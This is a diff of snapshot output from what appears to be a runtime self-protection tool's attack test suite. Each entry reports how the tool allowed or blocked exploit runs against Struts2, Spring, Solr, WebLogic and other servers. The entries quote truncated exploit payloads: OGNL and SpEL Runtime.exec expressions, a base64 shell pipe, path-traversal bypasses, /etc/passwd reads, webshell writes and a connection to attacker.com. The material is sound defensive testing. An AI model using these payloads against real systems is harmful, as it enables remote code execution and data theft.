       [./applications/accounting/webapp/accounting/index.jsp, .jsp]
       decided by: ./applications/accounting/webapp/accounting/index.jsp
 
-attacks/ofbiz-18.12.15-45507-java8: 263 of 6148 operations, 173 kinds, notices 564 breakages
+attacks/ofbiz-18.12.15-45507-java8: 263 of 6148 operations, 173 kinds, notices 572 breakages
   Connect ALLOW 101, Database ALLOW 4, Evaluate ALLOW 10, Evaluate RECORD 1, Include ALLOW 5, Load ALLOW 1, Query ALLOW 28, Resolve ALLOW 2, Serve ALLOW 1, Start BLOCK 1, UseFile ALLOW 109
   1 x Connect tcp for NOT_KNOWN NEAR | ALLOW CONNECT_PRIVATE OUTSIDE | org.apache.ofbiz.base.util.UtilXml
       [tcp://attacker.com:N]
@@ -423,7 +423,7 @@ attacks/ofbiz-18.12.15-45507-java8: 263 of 6148 operations, 173 kinds, notices 5
       [touch, /tmp/ohmyrasp-ofbizN-success]
       decided by: touch
 
-attacks/openfire-4.7.4-java17: 95 of 327 operations, 72 kinds, notices 190 breakages
+attacks/openfire-4.7.4-java17: 95 of 327 operations, 72 kinds, notices 188 breakages
   Connect ALLOW 33, Database ALLOW 1, Query ALLOW 10, Serve ALLOW 2, Serve BLOCK 2, UseFile ALLOW 47
   2 x Serve CLIENT for NOT_KNOWN NEAR | BLOCK MISLEAD_CHECK OUTSIDE | org.eclipse.jetty.servlet.FilterHolder
       [/setup/setup-s/%uNe%uNe/%uNe%uNe/user-create.jsp]
@@ -468,7 +468,7 @@ attacks/opentsdb-25826: 151 of 281 operations, 119 kinds, notices 408 breakages
       [/tmp/jruby-N/jrubyNjline-2.14.6.jar]
       decided by: /tmp/jruby-N/jrubyNjline-2.14.6.jar
 
-attacks/opentsdb-35476: 151 of 281 operations, 119 kinds, notices 418 breakages
+attacks/opentsdb-35476: 151 of 281 operations, 119 kinds, notices 419 breakages
   Connect ALLOW 43, Load ALLOW 2, Resolve ALLOW 16, Start ALLOW 8, UseFile ALLOW 81, UseFile BLOCK 1
   1 x Load LIBRARY in SCRIPT | ALLOW LOAD_CODE CONTENT | com.kenai.jffi.internal.StubLoader
       [/tmp/jffiN.so]
@@ -507,7 +507,7 @@ attacks/opentsdb-35476: 151 of 281 operations, 119 kinds, notices 418 breakages
       [/tmp/jruby-N/jrubyNjline-2.14.6.jar]
       decided by: /tmp/jruby-N/jrubyNjline-2.14.6.jar
 
-attacks/rmi-codebase-java8: 12 of 12 operations, 8 kinds, notices 229 breakages
+attacks/rmi-codebase-java8: 12 of 12 operations, 8 kinds, notices 220 breakages
   Connect ALLOW 3, Load BLOCK 1, Resolve ALLOW 3, UseFile ALLOW 5
   1 x Connect http for PEER HERE in OBJECTS | ALLOW CONNECT_INSIDE OUTSIDE |
       [http://N.0.0.1:N/]
@@ -519,7 +519,7 @@ attacks/rmi-codebase-java8: 12 of 12 operations, 8 kinds, notices 229 breakages
       [http://N.0.0.1:N/]
       decided by: http://N.0.0.1:N/
 
-attacks/rmi-registry-bypass-java8: 8 of 8 operations, 5 kinds, notices 242 breakages
+attacks/rmi-registry-bypass-java8: 8 of 8 operations, 5 kinds, notices 237 breakages
   Connect ALLOW 2, Create BLOCK 1, Resolve ALLOW 3, UseFile ALLOW 2
   2 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE |
       [tcp://N.0.0.1:N]
@@ -528,7 +528,7 @@ attacks/rmi-registry-bypass-java8: 8 of 8 operations, 5 kinds, notices 242 break
       [java.lang.Runtime]
       decided by: java.lang.R
 
-attacks/rmi-registry-direct-java8: 7 of 7 operations, 5 kinds, notices 234 breakages
+attacks/rmi-registry-direct-java8: 7 of 7 operations, 5 kinds, notices 237 breakages
   Connect ALLOW 1, Create BLOCK 1, Resolve ALLOW 3, UseFile ALLOW 2
   1 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE |
       [tcp://N.0.0.1:N]
@@ -537,7 +537,7 @@ attacks/rmi-registry-direct-java8: 7 of 7 operations, 5 kinds, notices 234 break
       [java.lang.Runtime]
       decided by: java.lang.R
 
-attacks/rocketmq-2023-33246-java8: 76 of 131 operations, 56 kinds, notices 205 breakages
+attacks/rocketmq-2023-33246-java8: 76 of 131 operations, 56 kinds, notices 204 breakages
   Connect ALLOW 7, Load ALLOW 3, Resolve ALLOW 8, Start BLOCK 1, UseFile ALLOW 57
   1 x Start sh for PEER NEAR | BLOCK COMMAND_GRAMMAR OUTSIDE | org.apache.rocketmq.broker.filtersrv.FilterServerUtil
       [sh, -c, $@|sh, ., echo, echo, "dG91Y2ggL3RtcC9vaG15cmFzcC1yb2NrZXRtcTMzMjQ2LXN1Y2Nlc3M="|base64, -d|sh, -i;/bin/startfsrv.sh, -c, /rocketmq...
@@ -555,7 +555,7 @@ attacks/shiro-1.0.0-java8: 20 of 30 operations, 15 kinds, notices 149 breakages
       [/./admin]
       decided by: /./admin
 
-attacks/shiro-1.5.1-java8: 22 of 46 operations, 15 kinds, notices 153 breakages
+attacks/shiro-1.5.1-java8: 22 of 46 operations, 15 kinds, notices 148 breakages
   Evaluate ALLOW 4, Load ALLOW 2, Serve ALLOW 2, Serve BLOCK 1, UseFile ALLOW 13
   1 x Serve CLIENT for NOT_KNOWN NEAR | BLOCK MISLEAD_CHECK OUTSIDE | org.apache.catalina.core.StandardHostValve
       [/xxx/..;/admin/]
@@ -579,13 +579,13 @@ attacks/solr-2017-12629-rce-java8: 106 of 669 operations, 76 kinds, notices 283 
       [sh, -c, touch /tmp/ohmyrasp-solrN-success]
       decided by: touch /tmp/ohmyrasp-solrN-success
 
-attacks/solr-2017-12629-xxe-java8: 83 of 571 operations, 61 kinds, notices 208 breakages
+attacks/solr-2017-12629-xxe-java8: 83 of 571 operations, 61 kinds, notices 181 breakages
   Connect ALLOW 23, Include BLOCK 1, Query ALLOW 8, Resolve ALLOW 1, Serve ALLOW 2, UseFile ALLOW 48
   1 x Include  for NOT_KNOWN NEAR in DOCUMENT | BLOCK READ_PRIVATE OUTSIDE | org.apache.lucene.queryparser.xml.CoreParser
       [jar:file:///opt/solr/server/solr-webapp/webapp/WEB-INF/lib/lucene-queryparser-7.0.1.jar!/org/apache/lucene/queryparser/xml/LuceneCoreQuery....
       decided by: jar:file:///opt/solr/server/solr-webapp/webapp/WEB-INF/lib/lucene-queryparser-7....
 
-attacks/solr-2019-0193-java8: 106 of 682 operations, 77 kinds, notices 353 breakages
+attacks/solr-2019-0193-java8: 106 of 682 operations, 77 kinds, notices 361 breakages
   Connect ALLOW 32, Evaluate RECORD 1, Query ALLOW 8, Resolve ALLOW 2, Serve ALLOW 2, Start BLOCK 1, UseFile ALLOW 60
   1 x Evaluate SCRIPT for NOT_KNOWN NEAR | RECORD WRITE_CODE OUTSIDE | org.apache.solr.handler.dataimport.ScriptTransformer
       [function poc(){ java.lang.Runtime.getRuntime().exec("touch /tmp/ohmyrasp-solrN-success"); }]
@@ -594,19 +594,19 @@ attacks/solr-2019-0193-java8: 106 of 682 operations, 77 kinds, notices 353 break
       [touch, /tmp/ohmyrasp-solrN-success]
       decided by: touch
 
-attacks/solr-2019-17558-java8: 99 of 682 operations, 72 kinds, notices 275 breakages
+attacks/solr-2019-17558-java8: 99 of 682 operations, 72 kinds, notices 273 breakages
   Assign ALLOW 4, Connect ALLOW 33, Query ALLOW 7, Resolve ALLOW 2, Serve ALLOW 2, Start BLOCK 1, UseFile ALLOW 50
   1 x Start cat for NOT_KNOWN NEAR | BLOCK START_PROGRAM OUTSIDE | org.apache.velocity.util.introspection.UberspectImpl
       [cat, /etc/passwd]
       decided by: cat
 
-attacks/solr-remotestreaming-java8: 92 of 693 operations, 71 kinds, notices 238 breakages
+attacks/solr-remotestreaming-java8: 92 of 693 operations, 71 kinds, notices 236 breakages
   Assign ALLOW 2, Connect ALLOW 35, Connect BLOCK 1, Query ALLOW 3, Resolve ALLOW 1, Serve ALLOW 2, UseFile ALLOW 48
   1 x Connect file for NOT_KNOWN NEAR | BLOCK READ_PRIVATE OUTSIDE | org.apache.solr.common.util.ContentStreamBase
       [file:/etc/passwd]
       decided by: file:/etc/passwd
 
-attacks/spark-unacc-java8: 24 of 29 operations, 18 kinds, notices 172 breakages
+attacks/spark-unacc-java8: 24 of 29 operations, 18 kinds, notices 174 breakages
   Assign ALLOW 3, Connect ALLOW 10, Resolve ALLOW 3, Serve ALLOW 2, Start ALLOW 1, UseFile ALLOW 5
 
 attacks/spring-boot-jetty-3.2.4-java17: 18 of 78 operations, 15 kinds, notices 224 breakages
@@ -618,13 +618,13 @@ attacks/spring-boot-jetty-3.2.4-java17: 18 of 78 operations, 15 kinds, notices 2
       [/tmp/jetty-docbase.N.N/../../../../../../../etc/passwd]
       decided by: /etc/passwd
 
-attacks/spring-cloud-function-3.2.2-java8: 20 of 20 operations, 17 kinds, notices 163 breakages
+attacks/spring-cloud-function-3.2.2-java8: 20 of 20 operations, 17 kinds, notices 213 breakages
   Connect ALLOW 2, Evaluate BLOCK 1, Load ALLOW 1, Resolve ALLOW 2, UseFile ALLOW 14
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | org.springframework.expression.spel.standard.SpelExpression
       [T(java.lang.Runtime).getRuntime().exec("touch /tmp/ohmyrasp-springN-success")]
       decided by: T(java.lang.Runtime).getRuntime().exec("touch /tmp/ohmyrasp-springN-success")
 
-attacks/spring-cloud-gateway-3.1.0-java8: 23 of 23 operations, 20 kinds, notices 148 breakages
+attacks/spring-cloud-gateway-3.1.0-java8: 23 of 23 operations, 20 kinds, notices 149 breakages
   Connect ALLOW 3, Evaluate BLOCK 1, Load ALLOW 1, Resolve ALLOW 2, UseFile ALLOW 16
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | org.springframework.expression.spel.standard.SpelExpression
       [T(java.lang.Runtime).getRuntime().exec(new String[]{"sh","-c","id > /tmp/ohmyrasp-springN-success"})]
@@ -636,13 +636,13 @@ attacks/spring-data-commons-2.0.5-java8: 49 of 82 operations, 33 kinds, notices 
       [username[#this.getClass().forName("java.lang.Runtime").getRuntime().exec("touch /tmp/ohmyrasp-springN-success")]]
       decided by: username[#this.getClass().forName("java.lang.Runtime").getRuntime().exec("touch ...
 
-attacks/spring-messaging-5.0.4-java8: 19 of 31 operations, 14 kinds, notices 252 breakages
+attacks/spring-messaging-5.0.4-java8: 19 of 31 operations, 14 kinds, notices 253 breakages
   Connect ALLOW 1, Evaluate BLOCK 1, Resolve ALLOW 2, Serve ALLOW 2, UseFile ALLOW 13
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | org.springframework.expression.spel.standard.SpelExpression
       [T(java.lang.Runtime).getRuntime().exec('touch /tmp/ohmyrasp-springN-success')]
       decided by: T(java.lang.Runtime).getRuntime().exec('touch /tmp/ohmyrasp-springN-success')
 
-attacks/spring-rest-data-2.6.6-java8: 31 of 46 operations, 24 kinds, notices 282 breakages
+attacks/spring-rest-data-2.6.6-java8: 31 of 46 operations, 24 kinds, notices 279 breakages
   Connect ALLOW 2, Database ALLOW 2, Evaluate BLOCK 1, Query ALLOW 7, Serve ALLOW 1, UseFile ALLOW 18
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | org.springframework.expression.spel.standard.SpelExpression
       [T(java.lang.Runtime).getRuntime().exec(new java.lang.String(new byte[]{47,N,N,N,47,98,N,N,47,N,N,N,99,N,32,47,N,N,N,47,N,N,N,N,N,97,N,N,45,...
@@ -663,13 +663,13 @@ attacks/spring-security-oauth2-2.0.8-java8: 32 of 43 operations, 28 kinds, notic
       [touch, /tmp/ohmyrasp-springN-success]
       decided by: touch /tmp/ohmyrasp-springN-success
 
-attacks/spring-webmvc-5.3.17-java11: 104 of 198 operations, 74 kinds, notices 185 breakages
+attacks/spring-webmvc-5.3.17-java11: 104 of 198 operations, 74 kinds, notices 163 breakages
   Assign BLOCK 1, Connect ALLOW 36, Evaluate ALLOW 2, Include ALLOW 2, Resolve ALLOW 1, Serve ALLOW 5, UseFile ALLOW 57
   1 x Assign  for NOT_KNOWN NEAR | BLOCK CHANGE_SETTINGS OUTSIDE | org.apache.catalina.core.StandardHostValve
       [class.module.classLoader.resources.context.parent.pipeline.first.pattern]
       decided by: class.module.classLoader.resources.context.parent.pipeline.first.pattern
 
-attacks/struts2-s2-001-java8: 106 of 178 operations, 78 kinds, notices 261 breakages
+attacks/struts2-s2-001-java8: 106 of 178 operations, 78 kinds, notices 268 breakages
   Connect ALLOW 39, Evaluate ALLOW 9, Evaluate BLOCK 1, Include ALLOW 1, Resolve ALLOW 1, Serve ALLOW 7, UseFile ALLOW 48
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | ognl.Ognl
       [(new java.lang.ProcessBuilder(new java.lang.String[]{"touch","/tmp/ohmyrasp-sN-success"})).start()]
@@ -684,13 +684,13 @@ attacks/struts2-s2-005-java8: 110 of 219 operations, 78 kinds, notices 315 break
       [(aaaa)(('\uNcontext[\'xwork.MethodAccessor.denyMethodExecution\']\uNd\uNvccc')(\uNvccc\uNdnew java.lang.Boolean("false")))]
       decided by: (aaaa)(('\uNcontext[\'xwork.MethodAccessor.denyMethodExecution\']\uNd\uNvccc')(\...
 
-attacks/struts2-s2-007-java8: 110 of 193 operations, 76 kinds, notices 326 breakages
+attacks/struts2-s2-007-java8: 110 of 193 operations, 76 kinds, notices 238 breakages
   Connect ALLOW 39, Evaluate ALLOW 13, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 7, UseFile ALLOW 49
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       ['' + (#_memberAccess["allowStaticMethodAccess"]=true,#foo=new java.lang.Boolean("false"),#context["xwork.MethodAccessor.denyMethodExecution...
       decided by: ' + (#_memberAccess["allowStaticMethodAccess"]=true,#foo=new java.lang.Boolean("...
 
-attacks/struts2-s2-008-java8: 97 of 174 operations, 73 kinds, notices 229 breakages
+attacks/struts2-s2-008-java8: 97 of 174 operations, 73 kinds, notices 228 breakages
   Connect ALLOW 36, Evaluate ALLOW 5, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 6, UseFile ALLOW 48
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       [(#_memberAccess["allowStaticMethodAccess"]=true,#foo=new java.lang.Boolean("false"),#context["xwork.MethodAccessor.denyMethodExecution"]=#f...
@@ -702,37 +702,37 @@ attacks/struts2-s2-009-java8: 162 of 1588 operations, 108 kinds, notices 322 bre
       [(#context["xwork.MethodAccessor.denyMethodExecution"]=new java.lang.Boolean(false),#_memberAccess["allowStaticMethodAccess"]=new java.lang....
       decided by: (#context["xwork.MethodAccessor.denyMethodExecution"]=new java.lang.Boolean(fals...
 
-attacks/struts2-s2-012-java8: 102 of 178 operations, 71 kinds, notices 249 breakages
+attacks/struts2-s2-012-java8: 102 of 178 operations, 71 kinds, notices 252 breakages
   Connect ALLOW 39, Evaluate ALLOW 10, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 2, UseFile ALLOW 49
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       [(new java.lang.ProcessBuilder(new java.lang.String[]{"touch","/tmp/ohmyrasp-sN-success"})).start()]
       decided by: (new java.lang.ProcessBuilder(new java.lang.String[]{"touch","/tmp/ohmyrasp-sN-s...
 
-attacks/struts2-s2-013-java8: 105 of 180 operations, 76 kinds, notices 298 breakages
+attacks/struts2-s2-013-java8: 105 of 180 operations, 76 kinds, notices 249 breakages
   Connect ALLOW 39, Evaluate ALLOW 8, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 7, UseFile ALLOW 49
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       [(new java.lang.ProcessBuilder(new java.lang.String[]{"touch","/tmp/ohmyrasp-sN-success"})).start()]
       decided by: (new java.lang.ProcessBuilder(new java.lang.String[]{"touch","/tmp/ohmyrasp-sN-s...
 
-attacks/struts2-s2-015-java8: 105 of 182 operations, 73 kinds, notices 371 breakages
+attacks/struts2-s2-015-java8: 105 of 182 operations, 73 kinds, notices 262 breakages
   Connect ALLOW 36, Evaluate ALLOW 5, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 13, UseFile ALLOW 49
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       [#context['xwork.MethodAccessor.denyMethodExecution']=false,#m=#_memberAccess.getClass().getDeclaredField('allowStaticMethodAccess'),#m.setA...
       decided by: #context['xwork.MethodAccessor.denyMethodExecution']=false,#m=#_memberAccess.get...
 
-attacks/struts2-s2-016-java8: 97 of 167 operations, 73 kinds, notices 362 breakages
+attacks/struts2-s2-016-java8: 97 of 167 operations, 73 kinds, notices 251 breakages
   Assign ALLOW 1, Connect ALLOW 36, Evaluate ALLOW 5, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 6, UseFile ALLOW 47
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       [#context["xwork.MethodAccessor.denyMethodExecution"]=false,#f=#_memberAccess.getClass().getDeclaredField("allowStaticMethodAccess"),#f.setA...
       decided by: #context["xwork.MethodAccessor.denyMethodExecution"]=false,#f=#_memberAccess.get...
 
-attacks/struts2-s2-032-java8: 102 of 731 operations, 70 kinds, notices 289 breakages
+attacks/struts2-s2-032-java8: 102 of 731 operations, 70 kinds, notices 385 breakages
   Assign ALLOW 1, Connect ALLOW 43, Evaluate ALLOW 8, Evaluate BLOCK 1, Include ALLOW 2, Load ALLOW 2, Serve ALLOW 5, UseFile ALLOW 40
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       [#_memberAccess=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS,#res=@org.apache.struts2.ServletActionContext@getResponse(),#res.setCharacterEncodin...
       decided by: #_memberAccess=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS,#res=@org.apache.struts2....
 
-attacks/struts2-s2-045-java8: 117 of 763 operations, 79 kinds, notices 330 breakages
+attacks/struts2-s2-045-java8: 117 of 763 operations, 79 kinds, notices 228 breakages
   Connect ALLOW 49, Evaluate ALLOW 11, Evaluate BLOCK 1, Include ALLOW 2, Load ALLOW 2, Serve ALLOW 7, UseFile ALLOW 45
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       [(#nike='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com...
@@ -744,25 +744,25 @@ attacks/struts2-s2-046-java8: 118 of 764 operations, 80 kinds, notices 277 break
       [(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionCon...
       decided by: (#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#d...
 
-attacks/struts2-s2-048-java8: 166 of 1880 operations, 102 kinds, notices 442 breakages
+attacks/struts2-s2-048-java8: 166 of 1880 operations, 102 kinds, notices 337 breakages
   Connect ALLOW 55, Evaluate ALLOW 16, Evaluate BLOCK 2, Include ALLOW 2, Load ALLOW 1, Resolve ALLOW 1, Serve ALLOW 13, UseFile ALLOW 76
   2 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       [Gangster %{(#dm=@ognl]
       decided by: %{(#dm=@ognl
 
-attacks/struts2-s2-052-java8: 121 of 284 operations, 89 kinds, notices 207 breakages
+attacks/struts2-s2-052-java8: 121 of 284 operations, 89 kinds, notices 206 breakages
   Connect ALLOW 46, Create BLOCK 1, Evaluate ALLOW 10, Resolve ALLOW 1, Serve ALLOW 7, UseFile ALLOW 56
   1 x Create  for NOT_KNOWN NEAR in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | com.thoughtworks.xstream.mapper.CachingMapper
       [com.sun.xml.internal.ws.encoding.xml.XMLMessage$XmlDataSource]
       decided by: com.sun.xml.internal.ws.encoding.xml.XMLMessage$XmlDataSource
 
-attacks/struts2-s2-053-java8: 82 of 163 operations, 58 kinds, notices 353 breakages
+attacks/struts2-s2-053-java8: 82 of 163 operations, 58 kinds, notices 245 breakages
   Connect ALLOW 31, Evaluate ALLOW 10, Evaluate BLOCK 1, Resolve ALLOW 1, Serve ALLOW 1, UseFile ALLOW 38
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       [(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionCon...
       decided by: (#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#_memberAccess?(#_memberAccess=#d...
 
-attacks/struts2-s2-057-java8: 141 of 811 operations, 92 kinds, notices 353 breakages
+attacks/struts2-s2-057-java8: 141 of 811 operations, 92 kinds, notices 279 breakages
   Connect ALLOW 51, Evaluate ALLOW 11, Evaluate BLOCK 1, Include ALLOW 2, Load ALLOW 1, Resolve ALLOW 1, Serve ALLOW 8, UseFile ALLOW 66
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       [(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#ct=#request['struts.valueStack'].context).(#cr=#ct['com.opensymphony.xwork2.ActionContext.c...
@@ -774,13 +774,13 @@ attacks/struts2-s2-059-java8: 118 of 868 operations, 83 kinds, notices 256 break
       [(#context=#attr['struts.valueStack'].context).(#container=#context['com.opensymphony.xwork2.ActionContext.container']).(#ognlUtil=#containe...
       decided by: (#context=#attr['struts.valueStack'].context).(#container=#context['com.opensymp...
 
-attacks/struts2-s2-061-java8: 118 of 868 operations, 85 kinds, notices 369 breakages
+attacks/struts2-s2-061-java8: 118 of 868 operations, 85 kinds, notices 262 breakages
   Connect ALLOW 52, Evaluate ALLOW 12, Evaluate BLOCK 1, Include ALLOW 2, Load ALLOW 2, Serve ALLOW 5, UseFile ALLOW 44
   1 x Evaluate EXPRESSION for NOT_KNOWN NEAR | BLOCK WRITE_CODE OUTSIDE | com.opensymphony.xwork2.ognl.OgnlUtil
       [(#instancemanager=#application["org.apache.tomcat.InstanceManager"]).(#stack=#attr["com.opensymphony.xwork2.util.ValueStack.ValueStack"]).(...
       decided by: (#instancemanager=#application["org.apache.tomcat.InstanceManager"]).(#stack=#at...
 
-attacks/struts2-s2-066-java17: 123 of 221 operations, 88 kinds, notices 373 breakages
+attacks/struts2-s2-066-java17: 123 of 221 operations, 88 kinds, notices 296 breakages
   Connect ALLOW 41, Evaluate ALLOW 11, Include ALLOW 1, Load ALLOW 2, Resolve ALLOW 1, Serve ALLOW 6, UseFile ALLOW 60, UseFile BLOCK 1
   1 x UseFile WRITE TO_RUN for NOT_KNOWN NEAR in EXPRESSION | BLOCK WRITE_RUNNABLE OUTSIDE | org.apache.commons.io.FileUtils
       [/usr/local/tomcat/webapps/ROOT/upload/../shell.jsp, .jsp]
@@ -792,7 +792,7 @@ attacks/struts2-s2-067-java17: 124 of 222 operations, 89 kinds, notices 289 brea
       [/usr/local/tomcat/webapps/ROOT/upload/../shell.jsp, .jsp]
       decided by: ../shell.jsp
 
-attacks/teamcity-2023-42793-java17: 448 of 27485 operations, 274 kinds, notices 422 breakages
+attacks/teamcity-2023-42793-java17: 448 of 27485 operations, 274 kinds, notices 431 breakages
   Connect ALLOW 111, Database ALLOW 2, Evaluate ALLOW 20, Include ALLOW 2, Load ALLOW 5, Query ALLOW 35, Resolve ALLOW 4, Serve ALLOW 27, Start ALLOW 4, Start BLOCK 1, UseFile ALLOW 237
   1 x Serve CLIENT for NOT_KNOWN HERE | ALLOW MISLEAD_CHECK OUTSIDE | org.apache.catalina.core.StandardHostValve
       [/admin/../installLinks.jspf]
@@ -801,25 +801,25 @@ attacks/teamcity-2023-42793-java17: 448 of 27485 operations, 274 kinds, notices 
       [id]
       decided by: id
 
-attacks/teamcity-2024-27198-java17: 452 of 26380 operations, 277 kinds, notices 458 breakages
+attacks/teamcity-2024-27198-java17: 452 of 26380 operations, 277 kinds, notices 380 breakages
   Connect ALLOW 117, Database ALLOW 2, Evaluate ALLOW 19, Include ALLOW 2, Load ALLOW 5, Query ALLOW 34, Resolve ALLOW 6, Serve ALLOW 26, Serve BLOCK 1, Start ALLOW 4, UseFile ALLOW 236
   1 x Serve PROGRAM for NOT_KNOWN NEAR | BLOCK MISLEAD_CHECK OUTSIDE | org.apache.catalina.core.ApplicationHttpRequest
       [/app/rest/users;.jsp]
       decided by: /app/rest/users;.jsp
 
-attacks/tomcat-2017-12615-java8: 88 of 299 operations, 61 kinds, notices 253 breakages
+attacks/tomcat-2017-12615-java8: 88 of 299 operations, 61 kinds, notices 248 breakages
   Connect ALLOW 33, Evaluate ALLOW 3, Include ALLOW 3, Resolve ALLOW 1, Serve ALLOW 3, UseFile ALLOW 44, UseFile BLOCK 1
   1 x UseFile WRITE TO_RUN for NOT_KNOWN NEAR | BLOCK WRITE_RUNNABLE OUTSIDE | org.apache.catalina.webresources.DirResourceSet
       [/usr/local/tomcat/webapps/ROOT/ohmyraspN.jsp, .jsp]
       decided by: .jsp
 
-attacks/tomcat-9.0.116-34486-java8: 97 of 329 operations, 66 kinds, notices 152 breakages
+attacks/tomcat-9.0.116-34486-java8: 97 of 329 operations, 66 kinds, notices 160 breakages
   Connect ALLOW 37, Create BLOCK 1, Evaluate ALLOW 3, Include ALLOW 3, Load ALLOW 2, Resolve ALLOW 4, Serve ALLOW 1, UseFile ALLOW 46
   1 x Create  for PEER NEAR in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | org.apache.commons.collections.map.LazyMap
       [java.lang.Runtime]
       decided by: java.lang.Runtime
 
-attacks/tomcat-9.0.97-24813-java8: 101 of 330 operations, 70 kinds, notices 239 breakages
+attacks/tomcat-9.0.97-24813-java8: 101 of 330 operations, 70 kinds, notices 244 breakages
   Connect ALLOW 36, Create BLOCK 1, Evaluate ALLOW 3, Include ALLOW 3, Load ALLOW 2, Resolve ALLOW 2, Serve ALLOW 2, UseFile ALLOW 52
   1 x Create  for NOT_KNOWN NEAR in OBJECTS | BLOCK CREATE_TYPE CONTENT | org.apache.catalina.session.StandardSession
       [java.net.URL]
@@ -831,7 +831,7 @@ attacks/unomi-2020-13942-java8: 226 of 3166 operations, 159 kinds, notices 241 b
       [Runtime r = Runtime.getRuntime(); r.exec("touch /tmp/ohmyrasp-unomi-touch-success");]
       decided by: Runtime r = Runtime.getRuntime(); r.exec("touch /tmp/ohmyrasp-unomi-touch-succes...
 
-attacks/weblogic-12.2.1.3-14883-java8: 346 of 2911 operations, 227 kinds, notices 302 breakages
+attacks/weblogic-12.2.1.3-14883-java8: 346 of 2911 operations, 227 kinds, notices 291 breakages
   Connect ALLOW 91, Evaluate ALLOW 2, Include ALLOW 1, Resolve ALLOW 10, Serve BLOCK 1, Start ALLOW 3, UseFile ALLOW 238
   1 x Serve CLIENT for NOT_KNOWN NEAR | BLOCK MISLEAD_CHECK OUTSIDE | weblogic.servlet.internal.RequestEventsFilter
       [/console/css/%Ne%Ne%Nfconsole.portal]
@@ -855,7 +855,7 @@ attacks/weblogic-12.2.1.3-14883-java8: 346 of 2911 operations, 227 kinds, notice
       [/u01/oracle/wlserver/common/wlst/modules/jython-modules.jar/Lib/javaos$py.class]
       decided by: /u01/oracle/wlserver/common/wlst/modules/jython-modules.jar/Lib/javaos$py.class
 
-attacks/weblogic-12.2.1.3-21839-java8: 351 of 2918 operations, 229 kinds, notices 258 breakages
+attacks/weblogic-12.2.1.3-21839-java8: 351 of 2918 operations, 229 kinds, notices 259 breakages
   Connect ALLOW 91, Evaluate ALLOW 2, Include ALLOW 1, Load BLOCK 1, Resolve ALLOW 15, Start ALLOW 3, UseFile ALLOW 238
   1 x Load  for PEER NEAR | BLOCK LOAD_CODE OUTSIDE | weblogic.jndi.internal.ForeignOpaqueReference
       [ldap://host.docker.internal:N/test]
@@ -879,7 +879,7 @@ attacks/weblogic-12.2.1.3-21839-java8: 351 of 2918 operations, 229 kinds, notice
       [/u01/oracle/wlserver/common/wlst/modules/jython-modules.jar/Lib/javaos$py.class]
       decided by: /u01/oracle/wlserver/common/wlst/modules/jython-modules.jar/Lib/javaos$py.class
 
-attacks/weblogic-12.2.1.3-2894-java8: 364 of 3621 operations, 239 kinds, notices 396 breakages
+attacks/weblogic-12.2.1.3-2894-java8: 364 of 3621 operations, 239 kinds, notices 390 breakages
   Assign ALLOW 2, Connect ALLOW 94, Evaluate ALLOW 2, Include ALLOW 1, Resolve ALLOW 10, Serve ALLOW 2, Start ALLOW 3, UseFile ALLOW 249, UseFile BLOCK 1
